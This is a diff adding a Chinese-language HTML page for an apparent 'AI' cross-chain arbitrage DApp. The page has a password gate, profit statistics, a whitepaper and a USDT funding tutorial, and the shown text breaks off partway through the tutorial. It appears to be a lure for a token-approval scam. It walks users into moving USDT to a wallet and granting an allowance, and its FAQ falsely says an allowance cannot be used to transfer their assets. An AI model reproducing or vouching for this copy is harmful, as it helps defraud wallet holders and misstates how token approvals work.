@@ -1,0 +1,1373 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=2.0, user-scalable=yes, viewport-fit=cover">
+    <meta name="format-detection" content="telephone=no, email=no">
+    <meta name="color-scheme" content="light dark">
+    <title>AI Quant Run | 智能量化系统</title>
+    <style>
+        /* ===== 全局重置 ===== */
+        *, *::before, *::after { margin: 0; padding: 0; box-sizing: border-box; -webkit-tap-highlight-color: transparent; }
+
+        html { font-size: 16px; -webkit-text-size-adjust: 100%; }
+
+        body {
+            background: linear-gradient(135deg, #0a0f1e 0%, #0d1425 100%);
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+            min-height: 100vh;
+            min-height: 100dvh;
+            padding: clamp(6px, 2vw, 16px);
+            color: #e0e0e0;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        /* ===== 容器 ===== */
+        .container {
+            max-width: 1200px;
+            margin: 0 auto;
+            width: 100%;
+            padding: env(safe-area-inset-top) env(safe-area-inset-right) env(safe-area-inset-bottom) env(safe-area-inset-left);
+        }
+
+        /* ===== 页面切换 ===== */
+        .page { display: none; }
+        .page.active { display: block; }
+
+        /* ===== 卡片 ===== */
+        .card, .panel {
+            background: rgba(18, 25, 45, 0.95);
+            backdrop-filter: blur(12px);
+            -webkit-backdrop-filter: blur(12px);
+            border-radius: clamp(20px, 4vw, 28px);
+            padding: clamp(14px, 3vw, 24px);
+            border: 1px solid rgba(0, 255, 255, 0.3);
+            box-shadow: 0 8px 32px rgba(0, 0, 0, 0.4);
+        }
+
+        .sr-only {
+            position: absolute; width: 1px; height: 1px; padding: 0; margin: -1px;
+            overflow: hidden; clip: rect(0,0,0,0); white-space: nowrap; border: 0;
+        }
+
+        /* ===== 按钮通用 ===== */
+        .nav-btn, .back-btn, .announcement-btn, .password-btn, .apply-btn, .btn {
+            display: inline-flex; align-items: center; justify-content: center;
+            min-height: 44px; min-width: 44px;
+            padding: clamp(10px, 2vw, 16px) clamp(14px, 2.5vw, 20px);
+            border-radius: 50px;
+            font-size: clamp(14px, 2vw, 16px);
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            border: 1px solid rgba(0, 255, 255, 0.5);
+            background: rgba(0, 198, 255, 0.2);
+            color: #a0e0ff;
+            width: 100%;
+            text-align: center;
+            touch-action: manipulation;
+            user-select: none;
+            -webkit-user-select: none;
+        }
+        .nav-btn:active, .back-btn:active, .announcement-btn:active, .btn:active { transform: scale(0.97); opacity: 0.8; }
+        .nav-btn:hover, .back-btn:hover, .announcement-btn:hover { background: rgba(0, 198, 255, 0.35); color: #ffffff; }
+        .btn:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
+
+        /* ===== 双按钮布局 ===== */
+        .double-buttons {
+            display: flex; justify-content: center; gap: clamp(8px, 1.5vw, 12px);
+            margin-top: clamp(12px, 2vw, 16px); flex-wrap: wrap;
+        }
+        .double-buttons .nav-btn {
+            flex: 1; min-width: clamp(70px, 15vw, 100px); margin-bottom: 0;
+            padding: clamp(8px, 1.5vw, 12px) clamp(10px, 2vw, 16px);
+            font-size: clamp(12px, 1.8vw, 14px);
+        }
+
+        /* ===== 统计卡片 ===== */
+        .stats-card {
+            background: rgba(0, 204, 255, 0.1);
+            border: 1px solid rgba(0, 204, 255, 0.4);
+            border-radius: clamp(16px, 3vw, 20px);
+            padding: clamp(10px, 2vw, 16px);
+            margin: clamp(10px, 2vw, 16px) 0;
+            text-align: center;
+        }
+        .stats-card .stat-running-address {
+            font-size: clamp(12px, 1.8vw, 14px);
+            color: #88ffaa; margin-bottom: 6px; padding-bottom: 6px;
+            border-bottom: 1px dashed rgba(0, 204, 255, 0.4);
+            word-break: break-word;
+        }
+        .stats-card .stat-item { margin: 4px 0; font-size: clamp(13px, 1.8vw, 15px); }
+        .stats-card .stat-label { color: #aaa; margin-right: 6px; font-size: clamp(12px, 1.6vw, 14px); }
+        .stats-card .stat-value { color: #88ffaa; font-weight: bold; font-size: clamp(16px, 2.5vw, 20px); }
+        .stats-card .stat-sub { font-size: clamp(9px, 1.2vw, 11px); color: #8899aa; margin-top: 2px; }
+        .stats-card .stat-average { font-size: clamp(11px, 1.5vw, 13px); color: #99ccff; margin-top: 6px; padding-top: 6px; }
+        .stats-divider {
+            width: 70%; margin: 6px auto; height: 1px;
+            background: linear-gradient(90deg, transparent, rgba(0, 204, 255, 0.5), transparent);
+        }
+
+        /* ===== 输入框 ===== */
+        .password-input, .apply-input {
+            width: 100%; min-height: 44px;
+            padding: clamp(10px, 2vw, 14px) clamp(14px, 2.5vw, 18px);
+            font-size: clamp(15px, 2vw, 17px);
+            background: #0f1525; border: 1px solid #3a5a7a; border-radius: 50px;
+            color: #ffffff; text-align: center; outline: none;
+            -webkit-appearance: none; appearance: none;
+        }
+        .password-input:focus, .apply-input:focus {
+            border-color: #00ccff; box-shadow: 0 0 10px rgba(0, 204, 255, 0.3);
+        }
+        .password-input::placeholder, .apply-input::placeholder { color: #6688aa; }
+
+        /* ===== 公告 ===== */
+        .announcement-content { max-height: 70vh; overflow-y: auto; padding-right: 8px; -webkit-overflow-scrolling: touch; }
+        .announcement-section { margin-bottom: clamp(12px, 2vw, 16px); }
+        .announcement-section h3 {
+            color: #88ccff; font-size: clamp(16px, 2.2vw, 18px);
+            margin-bottom: 8px; padding-bottom: 4px; border-bottom: 1px solid #2a4a6a;
+        }
+        .announcement-section p, .announcement-section li {
+            color: #ccddee; font-size: clamp(13px, 1.8vw, 15px); line-height: 1.6;
+        }
+        .announcement-section ul { margin-left: clamp(16px, 3vw, 24px); }
+        .announcement-table { width: 100%; margin: 8px 0; border-collapse: collapse; }
+        .announcement-table td {
+            padding: clamp(4px, 1vw, 6px) clamp(6px, 1.2vw, 10px);
+            border-bottom: 1px solid #2a4a6a; color: #ccddee;
+            font-size: clamp(12px, 1.6vw, 14px);
+        }
+        .announcement-table td:first-child { font-weight: bold; color: #88ccff; }
+        .announcement-code {
+            background: #0a0f1a; padding: 3px 6px; border-radius: 6px;
+            font-family: monospace; font-size: clamp(11px, 1.4vw, 13px);
+            color: #88ffaa; word-break: break-all;
+        }
+
+        /* ===== 提示框 ===== */
+        .tip-box, .warning-tip {
+            background: rgba(0, 204, 255, 0.08);
+            border: 1px solid rgba(0, 204, 255, 0.3);
+            border-radius: clamp(14px, 2.5vw, 18px);
+            padding: clamp(8px, 1.5vw, 12px) clamp(10px, 2vw, 16px);
+            margin: clamp(10px, 2vw, 14px) 0; text-align: center;
+        }
+        .warning-tip {
+            background: rgba(255, 170, 68, 0.1);
+            border-color: rgba(255, 170, 68, 0.3); text-align: left;
+        }
+        .tip-box p, .warning-tip p {
+            color: #88ffaa; font-size: clamp(13px, 1.8vw, 15px); margin: 0; line-height: 1.5;
+        }
+        .warning-tip p { color: #ffcc88; }
+        .warning-tip strong { color: #ffaa44; }
+
+        /* ===== 白皮书 ===== */
+        .whitepaper { max-height: 70vh; overflow-y: auto; padding-right: 8px; -webkit-overflow-scrolling: touch; }
+        .whitepaper h1 {
+            font-size: clamp(20px, 3vw, 26px); color: #88ccff;
+            margin-bottom: 12px; padding-left: 14px; border-left: 4px solid #00ccff;
+        }
+        .whitepaper h2 {
+            font-size: clamp(17px, 2.4vw, 20px); color: #88ccff;
+            margin: 16px 0 8px; padding-bottom: 3px; border-bottom: 1px solid #2a4a6a;
+        }
+        .whitepaper h3 { font-size: clamp(15px, 2vw, 18px); color: #aaddff; margin: 12px 0 6px; }
+        .whitepaper p, .whitepaper li {
+            color: #ccddee; font-size: clamp(13px, 1.8vw, 15px); line-height: 1.6;
+        }
+        .whitepaper ul, .whitepaper ol { margin-left: clamp(16px, 3vw, 24px); }
+        .highlight {
+            background: rgba(0, 204, 255, 0.15); border-left: 3px solid #00ccff;
+            padding: clamp(8px, 1.5vw, 12px); margin: 10px 0; color: #ddeeff; border-radius: 4px;
+        }
+        .env-required {
+            background: rgba(0, 255, 136, 0.08);
+            border-left: 4px solid #88ffaa;
+            padding: clamp(10px, 2vw, 14px);
+            border-radius: 6px;
+            margin: 12px 0;
+        }
+        .env-required p {
+            color: #ccddee;
+            font-size: clamp(13px, 1.8vw, 15px);
+            line-height: 1.6;
+            margin: 0;
+        }
+
+        /* ===== 教程 ===== */
+        .tutorial-card .step {
+            background: #0f1525; border-radius: clamp(16px, 2.5vw, 20px);
+            padding: clamp(10px, 2vw, 14px); margin-bottom: clamp(10px, 1.8vw, 14px);
+            border-left: 4px solid #00ccff;
+        }
+        .tutorial-card .step-title {
+            font-size: clamp(15px, 2vw, 17px); color: #88ccff; margin-bottom: 8px;
+            display: flex; align-items: center; gap: 8px; flex-wrap: wrap;
+        }
+        .tutorial-card .step-number {
+            background: rgba(0, 204, 255, 0.2);
+            width: clamp(24px, 4vw, 30px); height: clamp(24px, 4vw, 30px);
+            border-radius: 50%; display: inline-flex; align-items: center; justify-content: center;
+            font-size: clamp(11px, 1.6vw, 13px); color: #88ccff; flex-shrink: 0;
+        }
+        .tutorial-card .step-content { color: #ccddee; font-size: clamp(12px, 1.6vw, 14px); padding-left: 4px; }
+        .tutorial-card .step-content ul { margin-left: clamp(14px, 2.5vw, 20px); }
+        .tutorial-card .step-content li { margin: 4px 0; padding-left: 4px; }
+        .tutorial-card .check {
+            color: #88ffaa; background: rgba(0, 255, 136, 0.1);
+            font-size: clamp(10px, 1.4vw, 12px); padding: 4px 10px;
+            border-radius: 20px; margin-top: 8px; display: inline-block;
+        }
+        .tutorial-icon { font-size: clamp(36px, 6vw, 48px); text-align: center; margin-bottom: 10px; }
+        .time-note {
+            background: rgba(0, 204, 255, 0.1); border-radius: clamp(16px, 2.5vw, 20px);
+            padding: clamp(8px, 1.5vw, 12px); font-size: clamp(12px, 1.6vw, 14px);
+            color: #aaddff; text-align: center;
+        }
+
+        /* ===== 运行面板 ===== */
+        .running-card { text-align: center; }
+        .ai-icon { font-size: clamp(44px, 8vw, 60px); animation: pulse 2s infinite; }
+        @keyframes pulse {
+            0% { transform: scale(1); opacity: 1; }
+            50% { transform: scale(1.05); opacity: 0.9; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+        .running-title {
+            font-size: clamp(18px, 3vw, 24px);
+            background: linear-gradient(135deg, #88ffaa, #88ccff);
+            -webkit-background-clip: text; background-clip: text; color: transparent;
+            margin: 12px 0 8px;
+        }
+        .status-badge {
+            display: inline-block;
+            background: rgba(0, 255, 136, 0.15);
+            border: 1px solid rgba(0, 255, 136, 0.5);
+            padding: clamp(4px, 1vw, 6px) clamp(10px, 2vw, 16px);
+            border-radius: 40px; font-size: clamp(11px, 1.6vw, 13px);
+            color: #88ffaa; margin-bottom: 14px;
+        }
+        .price-row {
+            background: #0f1525; border-radius: clamp(16px, 2.5vw, 20px);
+            padding: clamp(10px, 2vw, 14px); margin: 10px 0;
+        }
+        .price-label { color: #aaa; font-size: clamp(11px, 1.6vw, 13px); margin-bottom: 4px; }
+        .scan-text { color: #88ccff; font-size: clamp(11px, 1.6vw, 13px); margin-top: 4px; word-break: break-word; }
+        .zero-profit { color: #ddeeff; font-size: clamp(18px, 3vw, 24px); font-weight: bold; }
+
+        /* ===== 日志 ===== */
+        .log-area {
+            background: #0a0f1a; border-radius: clamp(16px, 2.5vw, 20px);
+            padding: clamp(8px, 1.5vw, 12px); text-align: left;
+            font-family: 'Courier New', monospace;
+            font-size: clamp(10px, 1.4vw, 12px);
+            color: #aaddff; max-height: clamp(150px, 30vh, 200px);
+            overflow-y: auto; -webkit-overflow-scrolling: touch;
+        }
+        .log-line {
+            padding: 3px 0; border-bottom: 1px solid #1a3a4a;
+            font-size: clamp(9px, 1.2vw, 11px); word-break: break-word;
+        }
+        .log-time { color: #88aacc; margin-right: 6px; }
+        .log-scan { color: #88ffaa; }
+        .log-gas { color: #ffcc88; }
+
+        /* ===== 状态面板 ===== */
+        .status-panel {
+            background: #0f1525; border-radius: clamp(16px, 2.5vw, 20px);
+            padding: clamp(10px, 2vw, 14px); margin: clamp(10px, 2vw, 14px) 0;
+        }
+        .wallet-row {
+            display: flex; justify-content: space-between; align-items: center;
+            border-bottom: 1px solid #2a4a6a; padding-bottom: 8px; margin-bottom: 8px;
+            flex-wrap: wrap; gap: 4px;
+        }
+        .wallet-row .label { color: #aaa; font-size: clamp(12px, 1.6vw, 14px); }
+        .wallet-row .address {
+            font-family: monospace; background: #0a0f1e;
+            padding: 3px 8px; border-radius: 40px;
+            font-size: clamp(11px, 1.4vw, 13px); color: #88ccff;
+            word-break: break-all; max-width: 70%;
+        }
+        .network-badge {
+            background: #0a2a3a; color: #88ffaa;
+            padding: 2px 8px; border-radius: 40px;
+            font-size: clamp(10px, 1.4vw, 12px);
+        }
+
+        /* ===== 按钮组 ===== */
+        .button-group {
+            display: flex; flex-direction: column;
+            gap: clamp(10px, 1.8vw, 14px); margin-top: clamp(14px, 2.5vw, 18px);
+        }
+        .btn-primary { background: linear-gradient(95deg, #0a3a5a, #0a2a4a); border: 1px solid #00ccff66; color: #bbffff; }
+        .btn-primary:active { background: linear-gradient(95deg, #0a5a7a, #0a3a5a); }
+        .btn-success { background: linear-gradient(95deg, #0a5a6a, #0a3a5a); border: 1px solid #0ff; color: #ffffff; }
+        .btn-success:active { background: linear-gradient(95deg, #0a7a9a, #0a5a7a); }
+        .info-area {
+            background: #0a0f1a; margin-top: clamp(14px, 2.5vw, 18px);
+            padding: clamp(10px, 2vw, 14px); border-radius: clamp(18px, 3vw, 22px);
+            font-size: clamp(12px, 1.6vw, 14px); color: #aaddff; text-align: center;
+            border-left: 3px solid #00ccff; line-height: 1.6; word-break: break-word;
+        }
+
+        /* ===== 申请页 ===== */
+        .apply-notice {
+            background: rgba(0, 204, 255, 0.1);
+            border: 1px solid rgba(0, 204, 255, 0.4);
+            border-radius: clamp(16px, 2.5vw, 20px);
+            padding: clamp(10px, 2vw, 14px);
+            margin: clamp(10px, 2vw, 14px) 0; text-align: left;
+        }
+        .apply-notice .notice-title {
+            color: #88ccff; font-size: clamp(14px, 2vw, 16px); font-weight: bold; margin-bottom: 8px;
+        }
+        .apply-notice ul { margin-left: clamp(14px, 2.5vw, 20px); color: #ccddee; font-size: clamp(11px, 1.6vw, 13px); line-height: 1.6; }
+        .apply-notice li { margin: 4px 0; }
+        .apply-notice strong { color: #88ffaa; }
+        .error-msg { color: #ff8888; margin-top: 8px; font-size: clamp(11px, 1.6vw, 13px); line-height: 1.6; }
+
+        /* ===== 加载动画 ===== */
+        .loading-spinner {
+            display: inline-block; width: 14px; height: 14px;
+            border: 2px solid rgba(0, 204, 255, 0.3);
+            border-top-color: #00ccff; border-radius: 50%;
+            animation: spin 0.8s linear infinite; margin-right: 8px; vertical-align: middle;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        /* ===== 辅助 ===== */
+        .footer-note { color: #6688aa; font-size: clamp(9px, 1.2vw, 11px); margin-top: clamp(10px, 1.8vw, 14px); text-align: center; }
+        h2 { color: #bbddff; font-size: clamp(18px, 3vw, 24px); text-align: center; margin-bottom: 8px; }
+        p { color: #ccddee; font-size: clamp(13px, 1.8vw, 15px); line-height: 1.6; }
+        .join-tip {
+            background: rgba(0, 255, 136, 0.1);
+            border: 1px solid rgba(0, 255, 136, 0.3);
+            padding: clamp(8px, 1.5vw, 12px);
+            border-radius: clamp(14px, 2.5vw, 18px);
+            margin-top: clamp(10px, 2vw, 14px); text-align: center;
+        }
+        .join-tip p { color: #88ffaa; font-size: clamp(12px, 1.6vw, 14px); margin: 0; }
+
+        /* ===== DApp 钱包使用说明弹窗（底部按钮固定） ===== */
+        .wallet-guide-mask {
+            position: fixed;
+            inset: 0;
+            z-index: 9999;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: clamp(12px, 3vw, 24px);
+            background: rgba(5, 10, 20, 0.82);
+            backdrop-filter: blur(8px);
+            -webkit-backdrop-filter: blur(8px);
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.25s ease, visibility 0.25s ease;
+        }
+        .wallet-guide-mask.show {
+            opacity: 1;
+            visibility: visible;
+        }
+        .wallet-guide-modal {
+            width: 100%;
+            max-width: 480px;
+            max-height: min(85vh, 640px);
+            display: flex;
+            flex-direction: column;
+            overflow: hidden;
+            background: rgba(18, 25, 45, 0.98);
+            border: 1px solid rgba(0, 255, 255, 0.35);
+            border-radius: clamp(20px, 4vw, 28px);
+            box-shadow: 0 12px 40px rgba(0, 0, 0, 0.55);
+        }
+        .wallet-guide-body {
+            flex: 1 1 auto;
+            min-height: 0;
+            overflow-y: auto;
+            -webkit-overflow-scrolling: touch;
+            padding: clamp(18px, 3.5vw, 28px);
+            padding-bottom: 8px;
+        }
+        .wallet-guide-body h2 {
+            font-size: clamp(18px, 2.8vw, 22px);
+            color: #88ccff;
+            margin-bottom: 12px;
+            text-align: center;
+        }
+        .wallet-guide-body p {
+            color: #ccddee;
+            font-size: clamp(13px, 1.8vw, 15px);
+            line-height: 1.6;
+            margin-bottom: 10px;
+        }
+        .wallet-guide-body ol {
+            margin: 10px 0 4px 1.2em;
+            color: #ccddee;
+            font-size: clamp(13px, 1.8vw, 15px);
+            line-height: 1.65;
+        }
+        .wallet-guide-body ol li {
+            margin-bottom: 12px;
+        }
+        .wallet-guide-body ol strong {
+            color: #88ffaa;
+        }
+        .wallet-guide-body a {
+            color: #00ccff;
+            word-break: break-all;
+            text-decoration: none;
+        }
+        .wallet-guide-body a:hover {
+            text-decoration: underline;
+            color: #88e0ff;
+        }
+        .wallet-guide-warning {
+            background: rgba(255, 170, 68, 0.1);
+            border: 1px solid rgba(255, 170, 68, 0.3);
+            border-radius: clamp(12px, 2vw, 16px);
+            padding: clamp(8px, 1.5vw, 12px);
+            margin: 12px 0 0;
+        }
+        .wallet-guide-warning p {
+            color: #ffcc88;
+            font-size: clamp(12px, 1.6vw, 14px);
+            margin: 0;
+        }
+        .wallet-guide-footer {
+            flex: 0 0 auto;
+            padding: 12px clamp(18px, 3.5vw, 28px) calc(14px + env(safe-area-inset-bottom, 0px));
+            border-top: 1px solid rgba(0, 204, 255, 0.2);
+            background: rgba(14, 20, 36, 0.98);
+        }
+        .wallet-guide-close {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            width: 100%;
+            min-height: 48px;
+            padding: 12px 18px;
+            border-radius: 50px;
+            font-size: clamp(14px, 2vw, 16px);
+            font-weight: 600;
+            cursor: pointer;
+            border: 1px solid rgba(0, 255, 255, 0.5);
+            background: linear-gradient(95deg, #0a3a5a, #0a2a4a);
+            color: #bbffff;
+            touch-action: manipulation;
+            user-select: none;
+            -webkit-user-select: none;
+            transition: all 0.2s ease;
+        }
+        .wallet-guide-close:active {
+            transform: scale(0.97);
+            opacity: 0.85;
+        }
+        .wallet-guide-close:hover {
+            background: linear-gradient(95deg, #0a5a7a, #0a3a5a);
+            color: #ffffff;
+        }
+        body.modal-open {
+            overflow: hidden;
+        }
+
+        /* ===== 窄屏 ===== */
+        @media (max-width: 360px) {
+            .double-buttons .nav-btn { min-width: 60px; font-size: 11px; padding: 6px 8px; }
+            .wallet-row { flex-direction: column; align-items: stretch; gap: 4px; }
+            .wallet-row .address { max-width: 100%; word-break: break-all; }
+        }
+        /* ===== 大屏 ===== */
+        @media (min-width: 768px) {
+            .card, .panel { padding: 28px 32px; }
+            .double-buttons .nav-btn { flex: 0 1 auto; min-width: 120px; }
+        }
+        @supports (padding: env(safe-area-inset-top)) {
+            .container {
+                padding-left: env(safe-area-inset-left);
+                padding-right: env(safe-area-inset-right);
+            }
+        }
+    </style>
+</head>
+<body>
+<div class="container">
+
+    <!-- ===== 页面1：密码验证 ===== -->
+    <div id="passwordPage" class="card page active">
+        <div style="font-size:clamp(40px, 8vw, 56px); text-align:center;">🔐</div>
+        <h2>AI 量化系统</h2>
+
+        <div class="stats-card">
+            <div class="stat-running-address">🏃 运行地址：<span id="runningAddressCount">--</span></div>
+            <div class="stat-item">
+                <span class="stat-label">💰 目前总运行资金：</span>
+                <span class="stat-value" id="totalFunds">--</span>
+                <span class="stat-label"> U</span>
+                <div class="stat-sub">每5分钟刷新一次</div>
+            </div>
+            <div class="stat-average">📊 单地址平均运行资金：<span id="avgFundsPerAddress">--</span> U</div>
+            <div class="stats-divider"></div>
+            <div class="stat-item">
+                <span class="stat-label">📈 最新24小时平均每个地址收益：</span>
+                <span class="stat-value" id="dailyProfit">--</span>
+                <span class="stat-label"> U</span>
+                <div class="stat-sub">每天中午12点刷新平均收益</div>
+            </div>
+        </div>
+
+        <button id="announcementBtn" class="announcement-btn" type="button">📢 最新公告</button>
+
+        <p style="text-align:center; margin:clamp(10px, 2vw, 14px) 0; font-size:clamp(13px, 1.8vw, 15px);">请输入访问密码</p>
+        <label for="passwordInput" class="sr-only">访问密码</label>
+        <input type="password" id="passwordInput" class="password-input" placeholder="请输入密码" autofocus inputmode="numeric">
+        <button id="submitPassword" class="password-btn" type="button">验证访问</button>
+        <div id="errorMsg" class="error-msg" role="alert" aria-live="polite"></div>
+
+        <div class="double-buttons">
+            <button id="whitepaperBtn" class="nav-btn" type="button">📄 白皮书</button>
+            <button id="tutorialBtn" class="nav-btn" type="button">📥 资金接入教程</button>
+            <button id="applyBtn" class="nav-btn" type="button">📝 申请访问</button>
+        </div>
+    </div>
+
+    <!-- ===== 页面2：白皮书 ===== -->
+    <div id="whitepaperPage" class="card page">
+        <button id="backToPasswordBtn" class="nav-btn" type="button">← 返回密码验证</button>
+        <div class="whitepaper">
+            <h1>📄 AI 全自动链上跨链价差系统</h1>
+            <p style="font-size:clamp(15px, 2vw, 18px); margin-bottom:16px;">让链上交易进入智能化时代</p>
+
+            <h2>⚠️ 风险声明（请先阅读）</h2>
+            <div class="highlight">
+                <p style="margin:0 0 8px;">本系统为链上自动化交易工具，<strong>不承诺任何收益</strong>，历史表现不代表未来结果。请在充分理解以下风险后再决定是否使用：</p>
+                <ul style="margin-left:20px; margin-top:6px;">
+                    <li><strong>智能合约风险：</strong>链上授权后，合约存在被利用或漏洞攻击的可能，可能导致资金损失。</li>
+                    <li><strong>策略失效风险：</strong>市场价差消失时，系统可能长期无交易，资金闲置。</li>
+                    <li><strong>Gas 成本风险：</strong>网络拥堵时，手续费可能高于套利利润。</li>
+                    <li><strong>授权风险：</strong>授权额度在有效期内可被调用，请勿授权超过承受范围的金额。</li>
+                    <li><strong>监管风险：</strong>不同司法辖区对链上套利的合规要求不同，请自行确认。</li>
+                    <li><strong>不可逆风险：</strong>链上交易一经确认无法撤销。</li>
+                </ul>
+            </div>
+
+            <h2>📖 系统概述</h2>
+            <p>在当前多链生态高速发展的背景下，不同公链、DEX、跨链桥以及流动性池之间，因市场供需变化、资金流动以及交易深度差异，持续产生大量短暂的价格偏离。这些价格偏离往往存在时间极短，依靠人工监控和手动操作难以及时捕捉。</p>
+            <p>AI 全自动链上跨链价差系统基于去中心化钱包生态运行，通过智能算法实时监测多链市场数据，自动识别存在利润空间的价格差，并完成交易执行流程，实现全天候自动化运行。</p>
+            <p>系统的核心目标并非预测市场涨跌，而是持续发现市场中的价格偏离机会，并通过自动化执行提升资金利用效率。</p>
+
+            <div class="highlight">⚠️ 此系统目前仅支持本金 <strong>2000 USDT</strong> 以下用户使用。<br>为保证系统持续运行，会对完成的收益自动收取 <strong>10%–20%</strong> 作为系统维护资金。</div>
+
+            <h2>🖥️ 运行环境要求</h2>
+            <p>本系统为链上 DApp 页面，<strong>必须在支持 DApp 内置浏览器的去中心化钱包中打开</strong>，才能正常连接钱包、发起授权并运行策略。</p>
+            <div class="env-required">
+                <p>✅ <strong>支持：</strong>任意内置 DApp 浏览器 / 注入 <code class="announcement-code">window.ethereum</code> 的去中心化钱包（如 MetaMask、Trust Wallet、imToken、Bitget Wallet、TokenPocket（TP钱包）等）。</p>
+                <p>❌ <strong>不支持：</strong>普通手机浏览器（Safari、Chrome 等）、微信内置浏览器、电脑端未安装钱包插件的情况。</p>
+                <p>📌 <strong>操作方式：</strong>复制本系统链接 → 在去中心化钱包的 DApp 浏览器中粘贴打开 → 连接钱包 → 授权运行。</p>
+            </div>
+            <div class="tip-box">
+                <p>💡 <strong>提示：</strong>如果在普通浏览器中打开，页面会提示"未检测到去中心化钱包"，这是正常现象，请按上述方式重新打开。</p>
+            </div>
+
+            <h2>🎯 核心优势</h2>
+            <h3>🤖 AI 全天候自动运行</h3>
+            <p>7×24 小时不间断监控链上市场，无需人工干预，平均每 30 秒完成一轮全链扫描。</p>
+            <h3>🔗 用户资产自持</h3>
+            <p>资金始终保留在用户个人钱包，平台不托管、不触碰私钥，仅通过链上授权调用额度。</p>
+            <h3>⚙️ 成本实时优化</h3>
+            <p>每笔交易前自动测算 Gas、跨链桥费、滑点，成本超过利润阈值时自动放弃该笔机会。</p>
+            <h3>📈 微价差捕捉</h3>
+            <p>聚焦 0.05%–0.20% 的高频微价差，避开大额交易对，降低市场冲击与滑点。</p>
+            <h3>🌐 多链实时监控</h3>
+            <p>同时监控 ETH 主网及 Arbitrum、Optimism、Base 等主流 L2 网络，自动识别跨链价差机会。</p>
+            <h3>🛡️ 智能风控体系</h3>
+            <p>每次交易前进行利润测算、Gas 评估、滑点检测，任一指标不达标即跳过。</p>
+
+            <h2>⚙️ 系统运行流程</h2>
+            <ul>
+                <li><strong>市场扫描</strong> — 实时监测多个链上生态</li>
+                <li><strong>机会识别</strong> — AI 自动发现价格偏离</li>
+                <li><strong>成本测算</strong> — 自动计算手续费和利润</li>
+                <li><strong>智能执行</strong> — 自动完成交易流程</li>
+                <li><strong>持续循环</strong> — 全天候自动化运行</li>
+            </ul>
+
+            <h2>👥 适用人群</h2>
+            <ul>
+                <li>✓ 已创建去中心化钱包、熟悉 DApp 授权流程的用户</li>
+                <li>✓ 希望参与链上市场但没有时间盯盘的用户</li>
+                <li>✓ 对跨链价差策略感兴趣的用户</li>
+            </ul>
+            <p><strong>不适用人群：</strong>不了解钱包授权机制、无法承受本金波动、期望短期高收益的用户。</p>
+
+            <h2>❓ 常见问题</h2>
+            <h3>1. 资金会被转走吗？</h3>
+            <p>资金始终在您的钱包地址内，系统仅通过授权调用 USDT 额度，无权转移您的资产。您可以随时在钱包中查看和撤销授权。</p>
+            <h3>2. 授权后能撤销吗？</h3>
+            <p>可以。在钱包的"授权管理"中可将额度改为 0，即可撤销授权。</p>
+            <h3>3. 需要一直开着页面吗？</h3>
+            <p>新地址前 24 小时只需启动即可运行；24 小时后需保持在运行页面。离开运行页面 120 分钟后会自动结束运行并释放名额。</p>
+            <h3>4. 收益多久结算？</h3>
+            <p>收益实时累积在您的钱包地址内，链上可查，无需提现操作。</p>
+            <h3>5. 亏损了怎么办？</h3>
+            <p>系统已内嵌风控阈值，理论上不会主动产生亏损交易。如遇异常请联系 Telegram（纸飞机）审核处理，最高赔付 1500 USDT。</p>
+            <h3>6. 为什么只能用去中心化钱包打开？</h3>
+            <p>普通浏览器无法与链上钱包通信，页面必须在支持 DApp 内置浏览器的钱包中打开，才能完成连接与授权。</p>
+
+            <h2>⚠️ 免责声明</h2>
+            <p>本文档仅用于说明系统运行机制，<strong>不构成任何投资建议、证券发行或募集行为</strong>。数字资产市场存在波动风险，用户需自行承担使用本系统产生的一切后果。团队保留随时修改系统规则与本文档内容的权利。</p>
+        </div>
+    </div>
+
+    <!-- ===== 页面3：资金接入教程 ===== -->
+    <div id="tutorialPage" class="card tutorial-card page">
+        <button id="backToPasswordFromTutorial" class="nav-btn" type="button">← 返回密码验证</button>
+        <div class="tutorial-icon">📥</div>
+        <h2>资金接入教程</h2>
+        <div style="text-align:center; margin-bottom:12px; font-size:clamp(11px, 1.6vw, 13px); color:#88aacc;">创建一个去中心化钱包后 · Ethereum（ERC20） USDT</div>
+
+        <div class="step">
+            <div class="step-title"><span class="step-number">0</span> 在钱包中创建 ETH 地址</div>
+            <div class="step-content">
+                <ul>
+                    <li>打开去中心化钱包，进入 <strong style="color:#88ccff">「钱包」</strong> 页面</li>
+                    <li>点击 <strong style="color:#88ccff">「添加钱包」</strong> 或 <strong style="color:#88ccff">「创建钱包」</strong></li>
+                    <li>选择 <strong style="color:#88ccff">Ethereum（ETH）</strong> 网络</li>
+                    <li>按提示备份助记词（<strong style="color:#ffaa88">务必离线保存，不要截图、不要发给任何人</strong>）</li>
+                    <li>创建完成后，你会获得一个以 <strong style="color:#88ccff">0x</strong> 开头的 42 位 ETH 地址</li>
+                </ul>
+                <div class="check">✅ ETH 地址创建成功</div>
+            </div>
+        </div>
+
+        <div class="step">
+            <div class="step-title"><span class="step-number">1</span> 复制钱包收款地址</div>
+            <div class="step-content">
+                <ul>
+                    <li>去中心化钱包点击 <strong style="color:#88ccff">「接收」</strong></li>
+                    <li>选择 <strong style="color:#88ccff">USDT</strong></li>
+                    <li>网络选择 <strong style="color:#88ccff">Ethereum（ERC20）</strong></li>
+                    <li>点击 <strong style="color:#88ccff">「复制地址」</strong></li>
+                </ul>
+                <div class="check">✅ 地址已复制到剪贴板</div>
+            </div>
+        </div>
+
+        <div class="step">
+            <div class="step-title"><span class="step-number">2</span> 去交易所提现</div>
+            <div class="step-content">
+                <ul>
+                    <li>回到交易所 → <strong>资产</strong> → <strong>提现</strong> → 选 <strong>USDT</strong></li>
+                    <li>网络选择 <strong>Ethereum（ERC20）</strong></li>
+                    <li>粘贴刚才复制的地址</li>
+                    <li>输入金额 → 点击 <strong>「确认」</strong></li>
+                </ul>
+            </div>
+        </div>
+
+        <div class="step">
+            <div class="step-title"><span class="step-number">⚠️ 重要步骤</span></div>
+            <div class="step-content">
+                <ul>
